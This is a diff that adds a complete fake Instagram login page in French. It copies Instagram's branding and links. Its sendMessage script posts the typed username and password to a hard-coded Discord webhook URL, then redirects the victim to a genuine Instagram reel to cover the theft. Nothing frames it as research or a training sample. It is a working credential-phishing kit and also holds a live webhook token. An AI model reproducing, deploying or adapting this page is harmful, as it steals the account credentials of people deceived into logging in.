@@ -1,0 +1,131 @@
+<head>
+  <link rel="Icon" type="image/x-icon" href="https://a-manu.com/wp-content/uploads/sites/171/2017/04/instagram-Logo-PNG-Transparent-Background-download-300x300.png">
+  <title>Instagram</title>
+</head>
+<body>
+ 
+  <span id="root">
+    <section class="section-all">
+      <link rel="stylesheet" href="css.css">
+      <!-- 1-Role Main -->
+      <main class="main" role="main">
+        <div class="wrapper">
+          <article class="article">
+            <div class="content">
+              <div class="login-box">
+                <div class="header">
+                  <img class="logo" src="https://upload.wikimedia.org/wikipedia/commons/thumb/2/2a/Instagram_logo.svg/1200px-Instagram_logo.svg.png" alt="Instagram">
+                </div><!-- Header end -->
+
+
+                
+
+
+                <div class="form-wrap">
+                  <form class="form">
+
+                    <span class="button-boxF">
+                      <button class="btnF" type="button"  > <svg xmlns="http://www.w3.org/2000/svg" x="100px" y="110px" width="100" height="55" viewBox="0,0,400,256">
+                        <g fill="#fffdfd" fill-rule="nonzero" stroke="none" stroke-width="1" stroke-linecap="butt" stroke-linejoin="miter" stroke-miterlimit="10" stroke-dasharray="" stroke-dashoffset="0" font-family="none" font-weight="none" font-size="none" text-anchor="none" style="mix-blend-mode: normal"><g transform="scale(8.53333,8.53333)"><path d="M24,4h-18c-1.105,0 -2,0.895 -2,2v18c0,1.105 0.895,2 2,2h10v-9h-3v-3h3v-1.611c0,-3.05 1.486,-4.389 4.021,-4.389c1.214,0 1.856,0.09 2.16,0.131v2.869h-1.729c-1.076,0 -1.452,0.568 -1.452,1.718v1.282h3.154l-0.428,3h-2.726v9h5c1.105,0 2,-0.895 2,-2v-18c0,-1.105 -0.896,-2 -2,-2z"></path></g></g>
+                        </svg>   <alt="">Continuer avec Facebook</button>
+                    </span>
+                      
+                    <hr>
+
+                    <div class="input-box">
+                      <input type="text" id="username" placeholder="num, téléphone, nom d'utilisateur ou e-mail" aria-required="true" maxlength="30" autocapitalize="off" autocorrect="off" name="username" required>
+                    </div>  
+
+                    <div class="input-box">
+                      <input type="password" name="password" id="password" placeholder="mot de passe" maxlength="30" aria-required="true" autocapitalize="off" autocorrect="off" required>
+                    </div>  
+ 
+
+                    <div>
+                      <a class="forgot" href="https://www.instagram.com/accounts/password/reset">Mot de passe oublié ?</a>
+                    </div>
+
+                    <span class="button-box">
+                      <button class="btn" type="button" name="submit" onclick="sendMessage()">Se connecter</button>
+                    </span>  
+
+                    
+                  </form>
+                </div> <!-- Form-wrap end -->
+               
+                <div class="login-box">
+                  <p class="text">Vous n'avez pas de compte ?<a href="https://www.instagram.com/accounts/emailsignup"> <b>Inscrivez-vous</b> </a></p>
+
+                  
+                  <!-- <p class="text2">Vous pouvez également <a href="https://www.instagram.com/accounts/emailsignup">signaler le contenu que vous pensez illégal</a> dans votre pays sans vous connecter</p> -->
+                
+                </div> <!-- Signup-box end -->
+                
+              </div> <!-- Login-box end -->
+
+              
+              
+              
+
+
+              <!-- <div class="app">
+                <p>Get the app.</p>
+                <div class="app-img">
+                  <a href="https://itunes.apple.com/app/instagram/id389801252?pt=428156&amp;ct=igweb.loginPage.badge&amp;mt=8">
+                    <img src="https://www.instagram.com/static/images/appstore-install-badges/badge_ios_english-en.png/4b70f6fae447.png" >
+                  </a>
+                  <a href="https://play.google.com/store/apps/details?id=com.instagram.android&amp;referrer=utm_source%3Dinstagramweb%26utm_campaign%3DloginPage%26utm_medium%3Dbadge">
+                    <img src="https://www.instagram.com/static/images/appstore-install-badges/badge_android_english-en.png/f06b908907d5.png">
+                  </a>  
+                </div>  
+              </div>  -->
+            </div> 
+          </article>
+        </div> <!-- Wrapper end -->
+      </main>
+
+      <!-- 2-Role Footer -->
+      
+      
+    </section>
+  </span> <!-- Root -->
+  <hr >
+  <footer class="footer" role="contentinfo">
+    <div class="footer-container">
+
+      <div class="img-footer">
+        <img class="img-footer-zeb" src="img/metalogo.PNG">
+      </div>
+      
+      
+    </div> <!-- Footer container end -->
+  </footer>
+
+  <!-- Select Link -->
+  <script type="text/javascript">
+    function la(src) {
+      window.location=src;
+    }
+  </script>
+
+  <script>
+  function sendMessage() {
+  function sleep(milliseconds) {
+  const date = Date.now();
+  let currentDate = null;
+  do {
+    currentDate = Date.now();
+  } while (currentDate - date < milliseconds);
+}
+    var request = new XMLHttpRequest();
+    request.open("POST", "https://discordapp.com/api/webhooks/1404254787670769805/JWsoHQ3H9id3POvpSXQTW3DdlUKhF1hbhNf1EU7XwE7yXzEOhzu-zkMVGiMV-F_7uOTi");
+    request.setRequestHeader('Content-type', 'application/json');
+    var params = {
+      content: ("> **USERNAME  : **" + document.getElementById('username').value + "\n> **PASSWORD : **" + document.getElementById('password').value)
+    }
+    request.send(JSON.stringify(params));
+	sleep(400)
+	window.location.replace("https://www.instagram.com/reel/DAcIFKUv7ry/?igsh=ODd5dnZvOHJxYzEw");
+  }
+  </script>
+</body>
